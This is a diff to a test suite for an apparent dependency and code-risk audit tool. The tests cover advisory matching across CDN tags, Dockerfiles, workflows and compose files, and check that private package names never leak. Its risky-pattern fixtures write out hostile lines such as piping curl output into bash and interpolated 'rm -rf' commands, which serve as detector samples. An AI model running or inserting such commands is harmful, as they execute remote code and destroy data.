@@ -378,6 +378,21 @@ test('TEST-9503 advisories name the identifier, the range and whether the versio
   assert.equal(part(r2, 'advisories').status, 'partial');
   assert.ok(r2.json.notes.some((n) => /some-widget/.test(n)), 'a cdnjs name with no known npm name is a gap');
   assert.ok(!s2.seen.some((q) => /some-widget/.test(q.body)));
+  // other spellings of the same sources are read, and what is not read is a gap
+  const FROM = 'FROM nginx:1.19.0\n';
+  const d3 = repo({
+    'a.html': '<script src="//cdnjs.cloudflare.com/ajax/libs/jquery/3.4.1/jquery.min.js"></script>\n<script src="https://cdn.jsdelivr.net/combine/npm/vue@2.6.14,npm/react@16.0.0/umd/react.js"></script>\n',
+    'a/Dockerfile_web': FROM, 'b/Dockerfile2': FROM, 'c/Dockerfile.dev': FROM, 'd/app.dockerfile': FROM,
+    '.github/workflows/f.yml': 'steps: [{ uses: octo/old@v40 }, {"uses": "octo/download@v4.0.0"}]\n', 'compose.yml': 'services: { p: { image: "httpd:2.4.1" } }\n',
+  });
+  const s3 = await osv(ANSWERS); const r3 = await audit(d3, ['--advisory-url', s3.url]); await s3.close();
+  const at3 = new Set(r3.json.findings.filter((f) => f.in_range === 'yes').map((f) => `${f.advisory} ${f.file}`));
+  for (const k of ['GHSA-jq-1 a.html', 'GHSA-vue-1 a.html', 'GHSA-react-1 a.html', 'BIT-nginx-1 a/Dockerfile_web', 'BIT-nginx-1 b/Dockerfile2', 'BIT-nginx-1 c/Dockerfile.dev', 'BIT-nginx-1 d/app.dockerfile', 'GHSA-act-2 .github/workflows/f.yml', 'GHSA-act-1 .github/workflows/f.yml', 'BIT-apache-1 compose.yml']) assert.ok(at3.has(k), k);
+  assert.equal(part(r3, 'advisories').status, 'complete', r3.json.notes.join('; '));
+  const d4 = repo({ 'x.html': '<script src="https://cdn.jsdelivr.net/gh/o/r@1/x.js"></script>\n<script defer src="https://scripts.example.com/lib-1.0.js"></script>\n', 'wide/requirements.txt': Buffer.from('flask==1.0\n', 'utf16le'), '.github/workflows/g.yml': 'steps:\n  - uses: >-\n      octo/old@v40\n', 'compose.yml': 'a:\n  image:\n    nginx:1.19\n' });
+  const s4 = await osv({}); const r4 = await audit(d4, ['--advisory-url', s4.url]); await s4.close();
+  for (const f of ['x.html:1', 'x.html:2', 'wide/requirements.txt', 'g.yml:2', 'compose.yml:2']) assert.ok(r4.json.notes.some((n) => n.includes(f)), `${f} is a gap`);
+  assert.equal(part(r4, 'advisories').status, 'partial');
 });
 
 test('TEST-9504 an unavailable or skipped source never reads as clean', async () => {
@@ -470,6 +485,8 @@ const JS = [
   'execSync(`curl -s ${u} | bash`);',
   'exec(`rm -rf ${dir}`);',
   'fs.chmodSync(path.join(a, b), 0o777);',
+  'execSync("curl -s https://example.com |& bash");',
+  'execSync(`/bin/rm -rf ${dir}`);',
 ].join('\n');
 const JS_CLEAN = [
   '// eval(input); fs.chmodSync(a, 0o777)',
@@ -502,8 +519,8 @@ test('TEST-9505 risky patterns are reported at their lines and the controls are 
     'bad.sh shell-chmod-broad': [11, 12, 13, 21],
     'bin/tool shell-eval': [2],
     'bad.mjs node-eval': [1, 2],
-    'bad.mjs node-pipe-to-shell': [3],
-    'bad.mjs node-rm-interpolated': [4],
+    'bad.mjs node-pipe-to-shell': [3, 6],
+    'bad.mjs node-rm-interpolated': [4, 7],
     'bad.mjs node-chmod-broad': [5],
   });
   const same = risky.find((f) => f.file === 'bad.sh' && f.lines.includes(8));
@@ -575,11 +592,15 @@ test('TEST-9506 the audit writes only its report and sends only package names', 
   const hold = async (files, args = [], prepare = () => {}) => {
     const d = repo(files); prepare(d);
     const o = await osv({}); const x = await audit(d, ['--advisory-url', o.url, ...args]); await o.close();
-    return { sent: o.seen.map((q) => JSON.parse(q.body).package.name), notes: x.json.notes.join('\n'), status: part(x, 'advisories').status };
+    return { sent: o.seen.map((q) => JSON.parse(q.body).package.name), notes: x.json.notes.join('\n'), status: part(x, 'advisories').status, reason: part(x, 'advisories').reason };
   };
   const uses = (n) => ({ '.github/workflows/c.yml': `steps:\n  - uses: ${n}@v1\n` });
-  const spelled = await hold({ 'requirements.txt': 'Corp_Internal==1.0\n', 'package.json': JSON.stringify({ dependencies: { '@acme/w': '1.0.0' } }), ...uses('Acme/Tool') }, ['--private', 'Corp_Internal,acme/tool,@Acme/*,nowhere']);
-  assert.deepEqual(spelled.sent, []); assert.match(spelled.notes, /nowhere/, 'a --private entry that matches nothing is named'); assert.equal(spelled.status, 'partial');
+  const spelled = await hold({ 'requirements.txt': 'Corp_Internal==1.0\n', 'package.json': JSON.stringify({ dependencies: { '@acme/w': '1.0.0' } }), ...uses('Acme/Tool') }, ['--private', 'Corp_Internal', '--private', 'acme/tool,@Acme/*']);
+  assert.deepEqual(spelled.sent, [], 'every --private counts, in any spelling'); assert.equal(spelled.status, 'partial');
+  const typo = await hold({ 'package.json': JSON.stringify({ dependencies: { '@acme/w': '1.0.0', other: '1.0.0' } }) }, ['--private', '@acne']);
+  assert.deepEqual(typo.sent, [], 'nothing is sent while a --private entry matches no name'); assert.equal(typo.status, 'failed'); assert.match(typo.reason, /@acne/);
+  assert.deepEqual((await hold({ 'package.json': JSON.stringify({ dependencies: { '@acme/w': '1.0.0' } }) }, ['--private', 'acme'])).sent, [], 'a scope without its @');
+  assert.equal((await run(dir, ['--offline', '--out', 'a', '--out', 'b'])).rc, 2, 'another option given twice is a usage error');
   const ws = await hold({
     'package-lock.json': JSON.stringify({ lockfileVersion: 3, packages: { '': {}, 'node_modules/@corp/core': { resolved: 'packages/core', link: true }, 'packages/core': { name: '@corp/core', version: '1.0.0' } } }),
     'packages/web/package.json': JSON.stringify({ name: '@corp/web', dependencies: { '@corp/core': '^1.0.0', 'corp-lib': '^1.0.0' } }), 'packages/lib/package.json': JSON.stringify({ name: 'corp-lib' }),
@@ -593,6 +614,54 @@ test('TEST-9506 the audit writes only its report and sends only package names', 
   assert.deepEqual((await hold(uses('acme/private-deploy'), [], (d) => { git(d, 'remote', 'add', 'origin', 'git@github.com:me/app.git'); git(d, 'remote', 'add', 'upstream', 'git@github.com:acme/app.git'); })).sent, [], 'the owner of any remote counts');
   const local = await hold(uses('acme/x'), [], (d) => git(d, 'remote', 'add', 'origin', '/srv/git/app.git'));
   assert.equal(local.status, 'partial'); assert.match(local.notes, /owner of remote origin/);
+  // any sign of a private index or registry holds back every name whose public origin is not recorded
+  const REQ = { 'svc/requirements.txt': 'corp-a==1.0\n' };
+  const IDX = 'https://pypi.corp.example/simple';
+  const py = {
+    'own name in pyproject.toml': { ...REQ, 'libs/pyproject.toml': '[project]\nname = "Corp_A"\n' },
+    'own name in poetry': { ...REQ, 'libs/pyproject.toml': '[tool.poetry]\nname = \'corp-a\'\n' },
+    'own name in setup.cfg': { ...REQ, 'libs/setup.cfg': '[metadata]\nname = corp-a\n' },
+    'own name in setup.py': { ...REQ, 'libs/setup.py': 'from setuptools import setup\nsetup(version="1", name="corp.a")\n' },
+    'index in an included file': { ...REQ, 'svc/requirements.txt': '-r base.txt\ncorp-a==1.0\n', 'svc/base.txt': `-i ${IDX}\n` },
+    'index in another requirements file': { ...REQ, 'requirements-dev.txt': `--index-url=${IDX}\n` },
+    'glued -i': { 'requirements.txt': `-i${IDX}\ncorp-a==1.0\n` },
+    'index from a variable': { 'requirements.txt': '--extra-index-url ${CORP_INDEX}\ncorp-a==1.0\n' },
+    'no index': { 'requirements.txt': '--no-index\n--find-links wheels\ncorp-a==1.0\n' },
+    'pip.conf': { ...REQ, 'pip.conf': `[global]\nextra-index-url =\n    ${IDX}\n` },
+    'Dockerfile': { ...REQ, Dockerfile: `FROM scratch\nRUN pip install -i ${IDX} -r svc/requirements.txt\n` },
+    'workflow variable': { ...REQ, '.github/workflows/c.yml': `env:\n  PIP_INDEX_URL: ${IDX}\n` },
+    'uv index': { ...REQ, 'pyproject.toml': `[[tool.uv.index]]\nname = "corp"\nurl = "${IDX}"\n` },
+    'index after a byte order mark': { 'requirements.txt': `\ufeff-i ${IDX}\ncorp-a==1.0\n` },
+    'settings in another encoding': { ...REQ, 'pip.conf': Buffer.from(`[global]\nindex-url = ${IDX}\n`, 'utf16le') },
+    'a computed name in setup.py': { ...REQ, 'libs/setup.py': 'from setuptools import setup\nsetup(name=NAME)\n' },
+    'Pipfile source': { ...REQ, Pipfile: `[[source]]\nurl = "${IDX}"\nname = "corp"\n` },
+  };
+  for (const [why, f] of Object.entries(py)) { const h = await hold(f); assert.deepEqual(h.sent, [], why); assert.match(h.notes, /corp-a/, why); }
+  const NPM = { 'web/package.json': JSON.stringify({ dependencies: { 'corp-a': '1.0.0' } }) };
+  const REG = 'https://npm.corp.example/';
+  const npm = {
+    '.npmrc in another folder': { ...NPM, 'api/.npmrc': `registry=${REG}\n` }, 'spaces and quotes': { ...NPM, '.npmrc': `registry = "${REG}"\n` },
+    '.yarnrc.yml': { ...NPM, '.yarnrc.yml': `npmRegistryServer: "${REG}"\n` }, '.yarnrc': { ...NPM, '.yarnrc': `registry "${REG}"\n` }, 'bunfig.toml': { ...NPM, 'bunfig.toml': `[install]\nregistry = "${REG}"\n` },
+    'npm config in a Dockerfile': { ...NPM, Dockerfile: `FROM scratch\nRUN npm config set registry ${REG}\n` }, 'npm variable in a workflow': { ...NPM, '.github/workflows/c.yml': `env:\n  NPM_CONFIG_REGISTRY: ${REG}\n` },
+    'setup-node': { ...NPM, '.github/workflows/c.yml': `with:\n  registry-url: '${REG}'\n` },
+  };
+  for (const [why, f] of Object.entries(npm)) { const h = await hold(f); assert.deepEqual(h.sent, [], why); assert.match(h.notes, /corp-a/, why); }
+  const broken = await hold({ ...NPM, 'libs/package.json': '{ "name": "corp-a",\n<<<<<<< HEAD\n' });
+  assert.deepEqual(broken.sent, [], 'the own name in a package.json that is not valid JSON');
+  const scoped = await hold({ '.npmrc': `@corp:registry=${REG}\n`, 'package-lock.json': JSON.stringify({ lockfileVersion: 3, packages: { 'node_modules/@corp/x': { version: '1.0.0', resolved: 'https://registry.npmjs.org/@corp/x/-/x-1.0.0.tgz' } } }) });
+  assert.deepEqual(scoped.sent, [], 'a private scope counts for a lock entry too');
+  assert.deepEqual((await hold({ '.npmrc': `@corp:registry=${REG}\n`, 'i.html': '<script src="https://unpkg.com/@corp/ui@1.0.0"></script>\n' })).sent, [], 'and for a page');
+  const dark = await hold({ ...NPM, '.gitignore': '.npmrc\n' }, [], (d) => fs.mkdirSync(path.join(d, '.npmrc')));
+  assert.deepEqual(dark.sent, [], 'nothing is sent when a settings file cannot be read'); assert.equal(dark.status, 'failed'); assert.match(dark.reason, /\.npmrc/);
+  const token = await hold({ 'package.json': JSON.stringify({ dependencies: { [V.github]: '1.0.0', 'Not A Name': '1.0.0' } }) });
+  assert.deepEqual(token.sent, [], 'a name with the shape of a secret, or that is no name, is not sent'); assert.ok(!token.notes.includes(V.github));
+  // the controls: public origins do not hold a name back
+  const pub = await hold({
+    'requirements.txt': '--index-url https://pypi.org/simple\nflask==1.0\n', Pipfile: '[[source]]\nurl = "https://pypi.org/simple"\nname = "pypi"\n', 'pyproject.toml': '[project]\nname = "mine"\n',
+    'package.json': JSON.stringify({ name: 'app', dependencies: { lodash: '4.0.0' } }), '.npmrc': 'registry=https://registry.npmjs.org\nsave-exact=true\n',
+    '.github/workflows/c.yml': 'with:\n  registry-url: https://registry.npmjs.org\n',
+  });
+  assert.deepEqual(pub.sent.sort(), ['flask', 'lodash']);
   const files = await hold({ 'requirements.txt': 'corp_tool-1.0-py3-none-any.whl\nlibs/other\n./dist/x.tar.gz\ngit+https://git.corp.example/z.git\n' });
   assert.deepEqual(files.sent, [], 'a local file is not a package name'); assert.equal(files.status, 'partial');
   // the default output directory: only the pair, with a warning while git does not ignore it
@@ -695,6 +764,8 @@ test('TEST-9507 a fix needs an approved batch and the same test failing, then pa
   put(lk, { 'package-lock.json': '<<<<<<< broken\n', 'open.sh': "#!/bin/sh\necho 'x\n  rm -rf $T\n" });
   assert.match(await step(3, '--green', pick('package-lock.json')), /cannot be read/);
   assert.match(await step(3, '--green', pick('open.sh')), /cannot be read/);
+  put(lk, { 'package-lock.json': JSON.stringify({ lockfileVersion: 3, packages: { 'node_modules/p': { version: '1.0.1' } } }) });
+  assert.match(await step(3, '--green', pick('package-lock.json')), /no longer looked up/, 'a package that is not looked up is not fixed');
   put(lk, { 'package-lock.json': LOCK('2.0.0'), 'open.sh': '#!/bin/sh\nrm -rf "$T"\n' });
   await step(0, '--green', pick('package-lock.json'));
   await step(0, '--green', pick('open.sh'));
@@ -728,6 +799,13 @@ test('TEST-9508 the sweep result is recorded and a red batch stops the next one'
   assert.equal((await go('--verify', '--reverted', '--sweep-cmd', 'true')).rc, 0);
   assert.equal(last().status, 'reverted');
   assert.equal((await propose(ids.fix)).rc, 0, 'a proven revert unblocks');
+  // an item that another change removed does not lock the batch for good
+  await go('--approve', '--by', 'owner'); assert.equal((await go('--red', ids.fix, ...T)).rc, 0);
+  fs.rmSync(path.join(dir, 'fix.sh'));
+  assert.equal((await go('--verify', '--reverted', '--sweep-cmd', 'true')).rc, 0);
+  assert.equal(last().status, 'reverted');
+  put(dir, { 'fix.sh': '#!/bin/sh\nrm -rf $target\n' });
+  assert.equal((await propose(ids.fix)).rc, 0);
   // the green path: verify runs the item's test again before the sweep
   await go('--approve', '--by', 'owner'); await go('--red', ids.fix, ...T);
   put(dir, { 'fix.sh': FIXED }); assert.equal((await go('--green', ids.fix)).rc, 0);
